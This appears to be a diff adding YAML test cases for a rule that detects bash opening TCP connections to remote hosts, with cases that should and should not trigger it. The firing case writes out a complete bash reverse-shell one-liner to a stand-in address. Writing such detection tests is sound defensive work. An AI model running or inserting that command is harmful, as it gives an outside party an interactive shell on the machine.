@@ -1,0 +1,14 @@
+should_fire:
+  - name: bash holds a TCP connection to a remote host
+    events:
+      - exec: bash -c 'bash -i >& /dev/tcp/203.0.113.7/443 0>&1'
+      - network: {remote: '203.0.113.7:443'}
+should_not_fire:
+  - name: bash to a local database port
+    events:
+      - exec: bash -c 'echo > /dev/tcp/127.0.0.1/5432'
+      - network: {remote: '127.0.0.1:5432'}
+  - name: UDP from a shell
+    events:
+      - exec: bash -c 'echo hi > /dev/udp/192.168.1.5/514'
+      - network: {remote: '192.168.1.5:514', protocol: udp}
